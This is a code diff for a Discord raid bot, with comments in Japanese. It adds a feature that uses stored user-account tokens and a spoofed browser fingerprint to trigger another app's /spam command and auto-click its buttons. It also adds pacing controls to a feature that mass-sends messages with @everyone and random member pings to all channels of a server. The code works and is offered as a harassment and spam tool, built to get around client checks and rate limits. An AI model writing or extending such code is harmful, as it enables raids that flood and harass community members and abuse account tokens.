@@ -25,32 +25,35 @@
 #  - /tokenspam を新設。ユーザートークンだけで送るので seed 設置は不要
 #    → 送信先は複数指定（#・ID・名前）。未指定なら全チャンネル
 #
-# 【修正】/tokenspam を完全自動化
+# 【修正】/tokenspam を完全自動化＋ペース制御
 #  - 開始ボタン1回で、計画した合計通数を最後まで自動で撃ち切る（連打不要）
 #  - 合計送信数は 1〜500 で指定（上限 MAX_TOTAL）。チャンネルへは均等割り
-#  - ランダムメンションは 0＝使わない / 1〜10 で人数指定。0以外なら本文先頭に
-#    毎回ランダムなユーザーメンションを人数分付ける
+#  - interval 秒でチャンネルごとの間隔を指定（0＝最速 / 0.25 などの小数可）
+#  - ランダムメンションは 0＝使わない / 1〜10 で人数指定
 #  - 停止ボタン（🛑）でいつでも中断。進捗はパネルを2秒ごとに書き換え
-#  - 送信はワーカー40本＋トークン×チャンネルのバケットで律速（429は待つ）
+#
+# 【追加】/extspam（別垢から外部アプリを叩くレーン）
+#  - トークンは1つだけ使用（番号指定可・既定は1番）
+#  - 開始で対象チャンネルへ /spam を送信し、出てきたパネルのボタンを全自動で押す
+#  - メッセージ数は1ボタン=5通換算。5の倍数でない端数は切り捨て
+#  - 送信は POST /interactions（type2 → type3）。with_response でメッセージIDを取得
+#  - 押下間隔 delay 秒（0＝最速）。チャンネルは EXT_CONCURRENCY 並列
 #
 # 【修正】チャンネル解決をキャッシュ非依存に
-#  - guild.text_channels / get_channel はキャッシュ依存で、Bot未参加の
-#    ユーザーインストール環境だと常に0件になるため REST に変更
-#  - 一覧は「ユーザートークン → Botトークン → キャッシュ」の順で取得
+#  - 一覧は「ユーザートークン → Botトークン → キャッシュ」の順で REST 取得
 #  - ID・<#ID> は一覧に無くてもそのまま採用（スレッド等も指定可能）
 #  - 名前は一覧の完全一致（# は無視・大文字小文字無視）
 #
 # 【修正】/tokenspam の開始で即死していた件
 #  - worker() の idx に nonlocal が無く UnboundLocalError で落ちていた
-#  - 1件の失敗でループが死なないよう worker 内を個別 try で囲む
+#  - 1件の失敗でループが死なないよう個別 try で囲む
 #  - gather 側でも例外を拾って全ワーカーを畳み、必ず結果を表示する
-#  - タスクに done コールバックを付けて例外をログに残す（無反応化の防止）
+#  - タスクに done コールバックを付けて例外をログに残す
 #
 # 【修正】/bomb の全弾発射
 #  - 並列数（30コルーチン同時）は変更なし
 #  - ただしソケットは使い回す（limit_per_host=8）。
 #    30本を一気に張ると Broken pipe / gateway 14秒遅延で全滅するため。
-#    コルーチンは30本同時、接続は8本を使い回すだけなので体感は変わらない
 #  - 切断系（Broken pipe / 接続断）は待たずに即リトライ
 #  - 全弾GIF添付は既定OFF（BOMB_ATTACH）
 #  - 全体タイムアウトで gather を丸ごとキャンセルしない
@@ -61,6 +64,7 @@
 # ============================================================
 
 import asyncio
+import base64
 import io
 import json
 import os
@@ -70,6 +74,7 @@ import socket
 import threading
 import time
 import traceback
+import uuid
 from http.server import BaseHTTPRequestHandler, HTTPServer
 from typing import Optional
 
@@ -107,6 +112,13 @@ MENTION_MAX = 10            # ランダムメンションの最大人数
 TOKEN_CONCURRENCY = 40      # 同時送信ワーカー数（バケットで結局待たされる）
 MEMBER_CACHE_TTL = 600      # ランダムメンション用のメンバー一覧キャッシュ
 CHANNEL_CACHE_TTL = 120     # チャンネル一覧キャッシュ
+MAX_INTERVAL = 10.0         # interval の上限（秒）
+
+# /extspam
+MSG_PER_PRESS = 5           # 1ボタン = 5通換算（端数切り捨て用）
+MAX_PRESSES = 100           # 1チャンネルあたりの押下上限
+EXT_CONCURRENCY = 3         # 同時に進めるチャンネル数
+EXT_PRESS_DELAY = 0.5       # 既定の押下間隔（秒）
 
 # ソケットは絞って使い回す（張りすぎると Broken pipe で全滅する）
 SOCK_LIMIT = 32             # 全体の同時接続上限
@@ -479,16 +491,25 @@ def filter_ignore(owner: int, index: list[tuple[int, str]]) -> list[int]:
             if not (pats and any(name.lower().startswith(p) for p in pats))]
 
 # ==============================
-# /tokenspam の計画（パネルごとに保持）と実行中タスク
+# 計画・実行タスク
 # ==============================
 TOKEN_PLANS: dict[tuple, dict] = {}
 TOKEN_RUNS: dict[tuple, asyncio.Task] = {}
+EXT_PLANS: dict[tuple, dict] = {}
+EXT_RUNS: dict[tuple, asyncio.Task] = {}
 
-def token_plan_set(key: tuple, targets: list[int], count: int, mentions: int):
+def token_plan_set(key: tuple, targets: list[int], count: int, mentions: int, interval: float):
     # 増えすぎたら丸ごと捨てる（失われたパネルは「全ch・既定数」にフォールバック）
     if len(TOKEN_PLANS) > 200:
         TOKEN_PLANS.clear()
-    TOKEN_PLANS[key] = {"targets": targets, "count": count, "mentions": mentions}
+    TOKEN_PLANS[key] = {"targets": targets, "count": count,
+                        "mentions": mentions, "interval": interval}
+
+def ext_plan_set(key: tuple, targets: list[int], presses: int, delay: float, token_index: int):
+    if len(EXT_PLANS) > 200:
+        EXT_PLANS.clear()
+    EXT_PLANS[key] = {"targets": targets, "presses": presses,
+                      "delay": delay, "token_index": token_index}
 
 def run_done(task: asyncio.Task):
     """タスクが例外で死んでもログに残す（無反応化の防止）。"""
@@ -496,7 +517,7 @@ def run_done(task: asyncio.Task):
         return
     exc = task.exception()
     if exc is not None:
-        print(f"[tokenspam] タスク例外: {type(exc).__name__}: {exc}")
+        print(f"[task] 例外: {type(exc).__name__}: {exc}")
         traceback.print_exception(type(exc), exc, exc.__traceback__)
 
 # ==============================
@@ -573,7 +594,16 @@ def bucket(key: tuple, burst: float, per: float) -> Bucket:
 # HTTP
 # ==============================
 APP_ID: Optional[int] = None
+CMD_IDS: dict[str, int] = {}
 _session: Optional[aiohttp.ClientSession] = None
+
+SUPER_PROPS = base64.b64encode(json.dumps({
+    "os": "Windows", "browser": "Chrome", "device": "",
+    "system_locale": "ja-JP", "browser_user_agent": USER_UA,
+    "browser_version": "120.0.0.0", "os_version": "10",
+    "referrer": "", "referring_domain": "", "release_channel": "stable",
+    "client_build_number": 300000, "client_event_source": None,
+}).encode()).decode()
 
 def http() -> aiohttp.ClientSession:
     global _session
@@ -589,6 +619,9 @@ def http() -> aiohttp.ClientSession:
 
 def wh_url(token: str) -> str:
     return f"{API}/webhooks/{APP_ID}/{token}?wait=false"
+
+def snowflake() -> str:
+    return str((int(time.time() * 1000) - 1420070400000) << 22)
 
 async def _json(r) -> dict:
     try:
@@ -619,11 +652,7 @@ def _retry_after(r, body: dict) -> float:
 async def _post(url: str, payload: dict, headers=None, gif: Optional[bytes] = None,
                 timeout: float = 20.0, retries: int = RETRY_MAX,
                 deadline: Optional[float] = None, tag: str = ""):
-    """(成功, status)。429/5xx/切断は待って再送、401/403/404/4xxは即諦め。
-
-    timeout は「1回の試行」に対してだけ効かせる。
-    deadline（time.monotonic()基準）を過ぎたら諦める。
-    """
+    """(成功, status)。429/5xx/切断は待って再送、401/403/404/4xxは即諦め。"""
     for i in range(max(1, retries)):
         if deadline is not None and time.monotonic() >= deadline:
             return False, 0
@@ -670,7 +699,6 @@ async def _post(url: str, payload: dict, headers=None, gif: Optional[bytes] = No
         except asyncio.TimeoutError:
             print(f"[http]{tag} タイムアウト（{timeout:.0f}秒）")
         except (aiohttp.ClientConnectionError, OSError) as e:
-            # Broken pipe / 接続断。待たずにすぐ張り直す
             print(f"[http]{tag} 切断 {type(e).__name__}: {e}")
             wait = random.uniform(0.1, 0.4)
         except Exception as e:
@@ -690,6 +718,47 @@ async def user_send(utoken: str, cid: int, payload: dict, gif: Optional[bytes] =
     return await _post(f"{API}/channels/{cid}/messages", payload,
                        headers={"Authorization": utoken, "User-Agent": USER_UA},
                        gif=gif, timeout=timeout, retries=retries)
+
+async def interact(utoken: str, payload: dict, with_response: bool = False,
+                   retries: int = 6, tag: str = ""):
+    """ユーザートークンで /interactions を叩く。(status, body) を返す。"""
+    url = f"{API}/interactions" + ("?with_response=true" if with_response else "")
+    headers = {
+        "Authorization": utoken,
+        "User-Agent": USER_UA,
+        "X-Super-Properties": SUPER_PROPS,
+        "X-Discord-Locale": "ja-JP",
+        "Content-Type": "application/json",
+    }
+    for i in range(max(1, retries)):
+        try:
+            async with http().post(url, json=payload, headers=headers,
+                                   timeout=aiohttp.ClientTimeout(total=25)) as r:
+                if r.status == 429:
+                    body = await _json(r)
+                    await asyncio.sleep(_retry_after(r, body) + 0.3)
+                    continue
+                if r.status < 300:
+                    return r.status, await _json(r)
+                if r.status in (401, 403, 404):
+                    print(f"[interact]{tag} 即死 status={r.status} {await _text(r)}")
+                    return r.status, {}
+                print(f"[interact]{tag} status={r.status} {await _text(r)}")
+                await asyncio.sleep(0.4 * (i + 1))
+        except asyncio.CancelledError:
+            raise
+        except Exception as e:
+            print(f"[interact]{tag} {type(e).__name__}: {e}")
+            await asyncio.sleep(0.3)
+    return 0, {}
+
+def find_custom_id(message: dict) -> Optional[str]:
+    for row in message.get("components") or []:
+        for comp in row.get("components") or []:
+            cid = comp.get("custom_id")
+            if cid and comp.get("type") == 2:
+                return cid
+    return None
 
 async def user_me(token: str) -> Optional[dict]:
     try:
@@ -901,7 +970,6 @@ async def burst_here(interaction: discord.Interaction, n: int, mention: bool,
     gif = await take_gif(power)
     ok = fail = 0
 
-    # 1通目 = ACK（ここで必ず応答が返る）
     try:
         kw = {"content": body, "allowed_mentions": am}
         if embeds:
@@ -964,7 +1032,7 @@ async def burst_seeds(gid: int, cid: int, uid: int, n: int, mention: bool,
             seed["used"] = int(seed.get("used", 0)) + 1
             ok += 1
         elif status in (401, 403, 404):
-            seed["used"] = TOKEN_CAPACITY   # 死んだトークンは捨てる
+            seed["used"] = TOKEN_CAPACITY
             fail += 1
         else:
             seed["used"] = int(seed.get("used", 0)) + 1
@@ -1149,7 +1217,7 @@ class TokenSpamView(ui.View):
         if owner is None:
             return
         try:
-            await interaction.response.defer(ephemeral=True)   # 最初にACK
+            await interaction.response.defer(ephemeral=True)
         except Exception:
             return
 
@@ -1161,7 +1229,6 @@ class TokenSpamView(ui.View):
 
         plan = TOKEN_PLANS.get(key)
         if not plan:
-            # 再起動などで計画が消えていたら「全ch・既定数」で組み直す
             index = await list_channels(owner, interaction.guild)
             targets = filter_ignore(owner, index)
             if not targets:
@@ -1170,6 +1237,7 @@ class TokenSpamView(ui.View):
                 "targets": targets,
                 "count": min(MAX_TOTAL, max(1, len(targets)) * want_count(owner)),
                 "mentions": 0,
+                "interval": 0.0,
             }
         if not plan["targets"]:
             await update(interaction, "## ❌ **送信先がありません。**")
@@ -1206,6 +1274,7 @@ class TokenSpamView(ui.View):
         targets = list(plan["targets"])
         total = max(1, min(MAX_TOTAL, int(plan["count"])))
         k = max(0, min(MENTION_MAX, int(plan["mentions"])))
+        gap = max(0.0, min(MAX_INTERVAL, float(plan.get("interval") or 0.0)))
         tokens = alive_users(owner)
         if not tokens:
             TOKEN_RUNS.pop(key, None)
@@ -1215,12 +1284,7 @@ class TokenSpamView(ui.View):
         # チャンネルへ均等割り（端数は先頭のchへ）
         base, rem = divmod(total, len(targets))
         per = {cid: base + (1 if i < rem else 0) for i, cid in enumerate(targets)}
-        jobs: list[int] = []
-        while len(jobs) < total:
-            for cid in targets:
-                if per[cid] > 0:
-                    per[cid] -= 1
-                    jobs.append(cid)
+        per = {cid: n for cid, n in per.items() if n > 0}
 
         pool_members = await member_pool(interaction.guild) if k else []
         body = build_body(interaction.guild, self.mention, c["roles"])
@@ -1230,10 +1294,6 @@ class TokenSpamView(ui.View):
         stats = {"ok": 0, "fail": 0, "done": 0}
         bad: dict[int, int] = {}
         stop_ev = asyncio.Event()
-        queue: asyncio.Queue = asyncio.Queue()
-        for cid in jobs:
-            queue.put_nowait(cid)
-
         idx = 0
         lock = asyncio.Lock()
 
@@ -1247,18 +1307,16 @@ class TokenSpamView(ui.View):
                 try:
                     await interaction.edit_original_response(
                         content=f"# 🚀 **送信中…** {stats['done']}/{total}\n"
-                                f"🏠 {len(targets)}ch / 🎲 メンション {k}\n"
+                                f"🏠 {len(per)}ch / ⏱ {gap:g}秒 / 🎲 {k}人\n"
                                 f"✅ {stats['ok']} / ❌ {stats['fail']}")
                 except Exception:
                     pass
 
-        async def worker():
+        async def channel_run(cid: int, n: int):
             nonlocal idx
-            while True:
-                try:
-                    cid = queue.get_nowait()
-                except asyncio.QueueEmpty:
-                    return
+            for i in range(n):
+                if i and gap > 0:
+                    await asyncio.sleep(gap)
                 try:
                     async with lock:
                         t = tokens[idx % len(tokens)]
@@ -1292,22 +1350,22 @@ class TokenSpamView(ui.View):
                 finally:
                     stats["done"] += 1
 
-        print(f"[tokenspam] owner={owner} {len(targets)}ch 合計{total}通 メンション{k}")
+        print(f"[tokenspam] owner={owner} {len(per)}ch 合計{total}通 間隔{gap:g} メンション{k}")
         prog = asyncio.create_task(progress())
-        workers = [asyncio.create_task(worker()) for _ in range(min(TOKEN_CONCURRENCY, total))]
+        runners = [asyncio.create_task(channel_run(cid, n)) for cid, n in per.items()]
         cancelled = False
         try:
-            await asyncio.gather(*workers)
+            await asyncio.gather(*runners)
         except asyncio.CancelledError:
             cancelled = True
-            for w in workers:
-                w.cancel()
-            await asyncio.gather(*workers, return_exceptions=True)
+            for r in runners:
+                r.cancel()
+            await asyncio.gather(*runners, return_exceptions=True)
         except Exception as e:
             print(f"[tokenspam] gather例外: {type(e).__name__}: {e}")
-            for w in workers:
-                w.cancel()
-            await asyncio.gather(*workers, return_exceptions=True)
+            for r in runners:
+                r.cancel()
+            await asyncio.gather(*runners, return_exceptions=True)
         finally:
             stop_ev.set()
             try:
@@ -1318,12 +1376,223 @@ class TokenSpamView(ui.View):
             save_cfg()
 
         head = (f"# {'🛑 中断' if cancelled else '🚀 完了'} **{stats['done']}/{total}通**\n"
-                f"🏠 {len(targets)}ch / 🎲 メンション {k}\n"
+                f"🏠 {len(per)}ch / ⏱ {gap:g}秒 / 🎲 {k}人\n"
                 f"✅ {stats['ok']} / ❌ {stats['fail']}")
         if bad:
             worst = sorted(bad.items(), key=lambda x: -x[1])[:10]
             head += "\n" + "\n".join(f"・<#{cid}>: {cnt}ng" for cid, cnt in worst)
         print(f"[tokenspam] done ok={stats['ok']} ng={stats['fail']} cancelled={cancelled}")
+        await update(interaction, head)
+
+# ==============================
+# View: /extspam（/spam を撃ってボタンを全押し）
+# ==============================
+class ExtSpamView(ui.View):
+    def __init__(self, owner: int, mention: bool):
+        super().__init__(timeout=None)
+        self.owner = owner
+        self.mention = mention
+        flag = 1 if mention else 0
+        b1 = ui.Button(label="実行", style=discord.ButtonStyle.danger, emoji="🚀",
+                       custom_id=f"extspam:go:{flag}")
+        b1.callback = self.go
+        b2 = ui.Button(label="停止", style=discord.ButtonStyle.secondary, emoji="🛑",
+                       custom_id=f"extspam:stop:{flag}")
+        b2.callback = self.stop
+        self.add_item(b1)
+        self.add_item(b2)
+
+    async def _guard(self, interaction) -> Optional[int]:
+        owner = panel_owner(interaction, self.owner)
+        if not owner_ok(interaction, owner):
+            await reply(interaction, "## ❌ **このパネルは実行者専用です。**")
+            return None
+        if interaction.guild is None:
+            await reply(interaction, "## ❌ **サーバー内で実行してください。**")
+            return None
+        return owner or interaction.user.id
+
+    async def go(self, interaction: discord.Interaction):
+        owner = await self._guard(interaction)
+        if owner is None:
+            return
+        try:
+            await interaction.response.defer(ephemeral=True)
+        except Exception:
+            return
+
+        key = (owner, interaction.channel_id)
+        running = EXT_RUNS.get(key)
+        if running is not None and not running.done():
+            await update(interaction, "## ⚠️ **すでに実行中です**\n-# 🛑 で停止できます。")
+            return
+
+        plan = EXT_PLANS.get(key)
+        if not plan:
+            index = await list_channels(owner, interaction.guild)
+            targets = filter_ignore(owner, index)
+            plan = {"targets": targets, "presses": 2,
+                    "delay": EXT_PRESS_DELAY, "token_index": 1}
+        if not plan["targets"]:
+            await update(interaction, "## ❌ **送信先がありません。**")
+            return
+        if not alive_users(owner):
+            await update(interaction, "## ❌ **有効なユーザートークンがありません。**")
+            return
+        if "spam" not in CMD_IDS:
+            await update(interaction, "## ❌ **/spam のID未取得**\n-# 起動直後は少し待ってから再実行してください。")
+            return
+
+        task = asyncio.create_task(self.run(interaction, owner, key, plan))
+        task.add_done_callback(run_done)
+        EXT_RUNS[key] = task
+
+    async def stop(self, interaction: discord.Interaction):
+        owner = await self._guard(interaction)
+        if owner is None:
+            return
+        key = (owner, interaction.channel_id)
+        running = EXT_RUNS.get(key)
+        if running is None or running.done():
+            try:
+                await interaction.response.send_message("## ℹ️ **実行中ではありません。**", ephemeral=True)
+            except Exception:
+                pass
+            return
+        try:
+            await interaction.response.defer(ephemeral=True)
+        except Exception:
+            return
+        running.cancel()
+        await update(interaction, "🛑 **停止しました**")
+
+    async def run(self, interaction: discord.Interaction, owner: int, key: tuple, plan: dict):
+        targets = list(plan["targets"])
+        presses = max(1, min(MAX_PRESSES, int(plan["presses"])))
+        delay = max(0.0, min(5.0, float(plan.get("delay") or 0.0)))
+        tokens = alive_users(owner)
+        if not tokens:
+            EXT_RUNS.pop(key, None)
+            await update(interaction, "## ❌ **有効なユーザートークンがありません。**")
+            return
+        t = tokens[min(len(tokens), max(1, int(plan.get("token_index") or 1))) - 1]
+        gid = interaction.guild_id
+        cmd_id = CMD_IDS["spam"]
+        session = str(uuid.uuid4())
+        stats = {"ok": 0, "fail": 0, "done": 0}
+        bad: dict[int, int] = {}
+        stop_ev = asyncio.Event()
+        sem = asyncio.Semaphore(EXT_CONCURRENCY)
+        total = len(targets) * presses
+
+        opt = [{"type": 3, "name": "everyone", "value": "on" if self.mention else "off"}]
+
+        async def progress():
+            while True:
+                try:
+                    await asyncio.wait_for(stop_ev.wait(), timeout=PROGRESS_EVERY)
+                    return
+                except asyncio.TimeoutError:
+                    pass
+                try:
+                    await interaction.edit_original_response(
+                        content=f"# 🚀 **外部実行中…** {stats['done']}/{total}押下\n"
+                                f"🏠 {len(targets)}ch × {presses}押し（{presses * MSG_PER_PRESS}通/ch）\n"
+                                f"✅ {stats['ok']} / ❌ {stats['fail']}")
+                except Exception:
+                    pass
+
+        async def one(cid: int):
+            async with sem:
+                try:
+                    data = {
+                        "version": "1",
+                        "id": str(cmd_id),
+                        "name": "spam",
+                        "type": 1,
+                        "options": opt,
+                    }
+                    data["application_command"] = dict(data, options=opt)
+                    payload = {
+                        "type": 2,
+                        "application_id": str(APP_ID),
+                        "guild_id": str(gid),
+                        "channel_id": str(cid),
+                        "session_id": session,
+                        "nonce": snowflake(),
+                        "data": data,
+                    }
+                    status, body = await interact(t, payload, with_response=True, tag=f" cmd ch={cid}")
+                    msg = (body or {}).get("data") or {}
+                    mid = msg.get("id")
+                    custom_id = find_custom_id(msg)
+                    if status >= 300 or not mid or not custom_id:
+                        print(f"[extspam] ch={cid} パネル取得失敗 status={status}")
+                        stats["fail"] += presses
+                        stats["done"] += presses
+                        bad[cid] = bad.get(cid, 0) + presses
+                        return
+
+                    for i in range(presses):
+                        if i and delay > 0:
+                            await asyncio.sleep(delay)
+                        press = {
+                            "type": 3,
+                            "application_id": str(APP_ID),
+                            "guild_id": str(gid),
+                            "channel_id": str(cid),
+                            "message_id": str(mid),
+                            "session_id": session,
+                            "nonce": snowflake(),
+                            "data": {"component_type": 2, "custom_id": custom_id},
+                        }
+                        st, _ = await interact(t, press, tag=f" press ch={cid}")
+                        if 200 <= st < 300:
+                            stats["ok"] += 1
+                        else:
+                            stats["fail"] += 1
+                            bad[cid] = bad.get(cid, 0) + 1
+                        stats["done"] += 1
+                except asyncio.CancelledError:
+                    raise
+                except Exception as e:
+                    print(f"[extspam] ch={cid} 例外: {type(e).__name__}: {e}")
+                    stats["fail"] += 1
+                    stats["done"] += 1
+                    bad[cid] = bad.get(cid, 0) + 1
+
+        print(f"[extspam] owner={owner} {len(targets)}ch × {presses}押し delay={delay:g}")
+        prog = asyncio.create_task(progress())
+        runners = [asyncio.create_task(one(cid)) for cid in targets]
+        cancelled = False
+        try:
+            await asyncio.gather(*runners)
+        except asyncio.CancelledError:
+            cancelled = True
+            for r in runners:
+                r.cancel()
+            await asyncio.gather(*runners, return_exceptions=True)
+        except Exception as e:
+            print(f"[extspam] gather例外: {type(e).__name__}: {e}")
+            for r in runners:
+                r.cancel()
+            await asyncio.gather(*runners, return_exceptions=True)
+        finally:
+            stop_ev.set()
+            try:
+                await prog
+            except Exception:
+                pass
+            EXT_RUNS.pop(key, None)
+            save_cfg()
+
+        head = (f"# {'🛑 中断' if cancelled else '🚀 完了'} **{stats['done']}/{total}押下**\n"
+                f"🏠 {len(targets)}ch × {presses}押し（{presses * MSG_PER_PRESS}通/ch）\n"
+                f"✅ {stats['ok']} / ❌ {stats['fail']}")
+        if bad:
+            worst = sorted(bad.items(), key=lambda x: -x[1])[:10]
+            head += "\n" + "\n".join(f"・<#{cid}>: {cnt}ng" for cid, cnt in worst)
+        print(f"[extspam] done ok={stats['ok']} ng={stats['fail']} cancelled={cancelled}")
         await update(interaction, head)
 
 # ==============================
@@ -1359,7 +1628,7 @@ class BombView(ui.View):
         if owner is None:
             return
         try:
-            await interaction.response.defer(ephemeral=True)   # 最初にACK
+            await interaction.response.defer(ephemeral=True)
         except Exception:
             return
         cid = interaction.channel_id
@@ -1384,7 +1653,7 @@ class BombView(ui.View):
 
         cid = interaction.channel_id
         c = cfg(owner)
-        items = stock_take(owner, cid, STOCK_MAX)     # 全弾
+        items = stock_take(owner, cid, STOCK_MAX)
         if not items:
             await update(interaction, "## ℹ️ **弾倉は空です。**\n🧺 で貯めてください。")
             return
@@ -1457,7 +1726,6 @@ class BombView(ui.View):
 
         prog = asyncio.create_task(progress())
 
-        # --- 1発目だけ先に単独で撃って切り分ける ---
         try:
             first_ok = await shot(items[0], 1, probe=True)
             print(f"[bomb] プローブ結果={'OK' if first_ok else 'NG'} → 残り{total - 1}発を一斉発射")
@@ -1550,7 +1818,7 @@ def mention_of(interaction: discord.Interaction, arg: Optional[str]) -> bool:
     return bool(cfg(interaction.user.id)["mention"])
 
 # ==============================
-# /spam（seed 専用）
+# /spam（seed 専用・即応答）
 # ==============================
 @tree.command(name="spam", description="このチャンネルに送信（seed専用・1回6通・ボタン連打で増やせる）")
 @app_commands.allowed_installs(guilds=True, users=True)
@@ -1558,12 +1826,7 @@ def mention_of(interaction: discord.Interaction, arg: Optional[str]) -> bool:
 @app_commands.describe(everyone="@everyone の扱い（未指定＝自分の設定）")
 @app_commands.choices(everyone=MENTION_CHOICES)
 async def cmd_spam(interaction: discord.Interaction, everyone: Optional[str] = None):
-    try:
-        await interaction.response.defer(ephemeral=True)   # 最初にACK
-    except Exception as e:
-        print(f"[spam] defer失敗: {type(e).__name__}: {e}")
-        return
-
+    # defer しない（外部アプリから叩かれたとき type4 でメッセージIDを返すため）
     mention = mention_of(interaction, everyone)
     c = cfg(interaction.user.id)
     await panel(
@@ -1694,20 +1957,21 @@ async def cmd_spamall(interaction: discord.Interaction, everyone: Optional[str] 
     await panel(interaction, head, SpamAllView(interaction.user.id, mention))
 
 # ==============================
-# /tokenspam（ユーザートークン専用・seed不要・開始で全自動）
+# /tokenspam（ユーザートークンで直接送る・間隔指定可）
 # ==============================
 @tree.command(name="tokenspam",
-              description="ユーザートークンで一斉送信（複数ch指定可・空＝全ch・開始で自動連射）")
+              description="ユーザートークンで直接送信（複数ch・間隔・回数指定可・空＝全ch）")
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=False, private_channels=False)
 @app_commands.describe(
     channels="送信先（#メンション / ID / 名前をカンマ・空白区切りで複数可。空＝全チャンネル）",
     count=f"合計送信数（1〜{MAX_TOTAL}）。送信先へ均等に割り振る",
+    interval=f"チャンネルごとの送信間隔・秒（0＝最速 / 0.25 などの小数可 / 上限{MAX_INTERVAL:g}）",
     mentions=f"ランダムメンション数（0＝使わない / 1〜{MENTION_MAX}）",
     everyone="@everyone の扱い（未指定＝自分の設定）")
 @app_commands.choices(everyone=MENTION_CHOICES)
 async def cmd_tokenspam(interaction: discord.Interaction, channels: Optional[str] = None,
-                        count: int = DEFAULT_TOTAL, mentions: int = 0,
+                        count: int = DEFAULT_TOTAL, interval: float = 0.0, mentions: int = 0,
                         everyone: Optional[str] = None):
     try:
         await interaction.response.defer(ephemeral=True)
@@ -1721,21 +1985,19 @@ async def cmd_tokenspam(interaction: discord.Interaction, channels: Optional[str
     owner = interaction.user.id
     c = cfg(owner)
     if not c["usertokens"]:
-        await reply(interaction, "## ❌ **ユーザートークン未登録**\n"
-                                 "`/addusertoken` で登録してください。")
+        await reply(interaction, "## ❌ **ユーザートークン未登録**\n`/addusertoken` で登録してください。")
         return
     if not alive_users(owner):
-        await reply(interaction, "## ❌ **有効なトークンが0件**\n"
-                                 "`/myusertokens` で確認し、`/addusertoken` で登録し直してください。")
+        await reply(interaction, "## ❌ **有効なトークンが0件**\n`/myusertokens` で確認してください。")
         return
 
     count = max(1, min(MAX_TOTAL, int(count)))
     mentions = max(0, min(MENTION_MAX, int(mentions)))
+    gap = max(0.0, min(MAX_INTERVAL, float(interval)))
     mention = mention_of(interaction, everyone)
     explicit = bool(channels and channels.strip())
     unknown: list[str] = []
 
-    # 一覧は必ず REST から取る（Bot未参加でも解決できるように）
     index = await list_channels(owner, interaction.guild)
 
     if explicit:
@@ -1754,7 +2016,7 @@ async def cmd_tokenspam(interaction: discord.Interaction, channels: Optional[str
                                      "-# チャンネルを明示指定するか `/setignore` を確認してください。")
             return
 
-    token_plan_set((owner, interaction.channel_id), targets, count, mentions)
+    token_plan_set((owner, interaction.channel_id), targets, count, mentions, gap)
 
     per = count // len(targets)
     shown = ", ".join(f"<#{cid}>" for cid in targets[:15])
@@ -1762,17 +2024,99 @@ async def cmd_tokenspam(interaction: discord.Interaction, channels: Optional[str
         shown += f" ほか{len(targets) - 15}ch"
 
     head = (
-        f"🚀 **ユーザートークン一斉送信**（開始で全自動）\n"
+        f"🚀 **ユーザートークン直接送信**（開始で全自動）\n"
         f"📋 @everyone: {'つける' if mention else 'つけない'}\n"
         f"🎲 ランダムメンション: {mentions}人{'（なし）' if not mentions else ''}\n"
         f"🧑 トークン {len(alive_users(owner))}件 / 🏠 送信先 {len(targets)}ch"
         f"{'（全ch）' if not explicit else ''}\n"
         f"📮 合計 **{count}通**（1ch約{per}通・上限{MAX_TOTAL}）\n"
+        f"⏱ 間隔 **{gap:g}秒**{'（最速）' if gap == 0 else ''}\n"
         f"-# {shown}"
     )
     if unknown:
         head += f"\n-# ⚠️ 読めない指定: {', '.join(unknown[:5])}"
     await panel(interaction, head, TokenSpamView(owner, mention))
+
+# ==============================
+# /extspam（1トークンで /spam を撃ってボタンを全押し）
+# ==============================
+@tree.command(name="extspam",
+              description="別垢1つで /spam を送ってボタンを全自動押し（5通=1押し・端数切り捨て）")
+@app_commands.allowed_installs(guilds=True, users=True)
+@app_commands.allowed_contexts(guilds=True, dms=False, private_channels=False)
+@app_commands.describe(
+    channels="送信先（#メンション / ID / 名前をカンマ・空白区切りで複数可。空＝全チャンネル）",
+    count="1チャンネルあたりのメッセージ数（5の倍数。端数は切り捨て）",
+    token_index="使うユーザートークンの番号（1〜）",
+    delay=f"ボタン押下の間隔・秒（0＝最速 / 既定{EXT_PRESS_DELAY:g}）",
+    everyone="@everyone の扱い（未指定＝自分の設定）")
+@app_commands.choices(everyone=MENTION_CHOICES)
+async def cmd_extspam(interaction: discord.Interaction, channels: Optional[str] = None,
+                      count: int = 25, token_index: int = 1,
+                      delay: float = EXT_PRESS_DELAY, everyone: Optional[str] = None):
+    try:
+        await interaction.response.defer(ephemeral=True)
+    except Exception:
+        return
+
+    if interaction.guild is None:
+        await reply(interaction, "## ❌ **サーバー内で実行してください。**")
+        return
+
+    owner = interaction.user.id
+    tokens = alive_users(owner)
+    if not tokens:
+        await reply(interaction, "## ❌ **ユーザートークン未登録/全滅**\n`/addusertoken` で登録してください。")
+        return
+    token_index = max(1, min(len(tokens), int(token_index)))
+    if "spam" not in CMD_IDS:
+        await reply(interaction, "## ❌ **/spam のID未取得**\n-# 起動直後は少し待ってから再実行してください。")
+        return
+
+    count = max(MSG_PER_PRESS, count)
+    presses = min(MAX_PRESSES, count // MSG_PER_PRESS)
+    real = presses * MSG_PER_PRESS
+    cut = count - real
+    delay = max(0.0, min(5.0, float(delay)))
+    mention = mention_of(interaction, everyone)
+    explicit = bool(channels and channels.strip())
+    unknown: list[str] = []
+
+    index = await list_channels(owner, interaction.guild)
+    if explicit:
+        targets, unknown = resolve_channels(index, channels)
+        if not targets:
+            await reply(interaction, f"## ❌ **チャンネルが読めません**\n`{channels}`\n-# 一覧 {len(index)}件。")
+            return
+    else:
+        targets = filter_ignore(owner, index)
+        if not targets:
+            targets = [ch.id for ch in sendable(interaction.guild, interaction.user, owner)]
+        if not targets:
+            await reply(interaction, "## ❌ **送信先がありません。**")
+            return
+
+    ext_plan_set((owner, interaction.channel_id), targets, presses, delay, token_index)
+
+    shown = ", ".join(f"<#{cid}>" for cid in targets[:15])
+    if len(targets) > 15:
+        shown += f" ほか{len(targets) - 15}ch"
+
+    head = (
+        f"🧩 **外部アプリ実行**（/spam → ボタン全押し）\n"
+        f"📋 @everyone: {'つける' if mention else 'つけない'}\n"
+        f"🧑 使用トークン: **{token_index}番**（{len(tokens)}件中）\n"
+        f"🏠 送信先 {len(targets)}ch{'（全ch）' if not explicit else ''}\n"
+        f"📮 {presses}押し × {MSG_PER_PRESS}通 = **{real}通/ch**"
+        f"（合計 {real * len(targets)}通）\n"
+        f"⏱ 押下間隔 **{delay:g}秒**{'（最速）' if delay == 0 else ''}"
+    )
+    if cut:
+        head += f"\n-# ✂️ 端数 {cut}通は切り捨て（5の倍数に丸め）"
+    if unknown:
+        head += f"\n-# ⚠️ 読めない指定: {', '.join(unknown[:5])}"
+    head += f"\n-# {shown}"
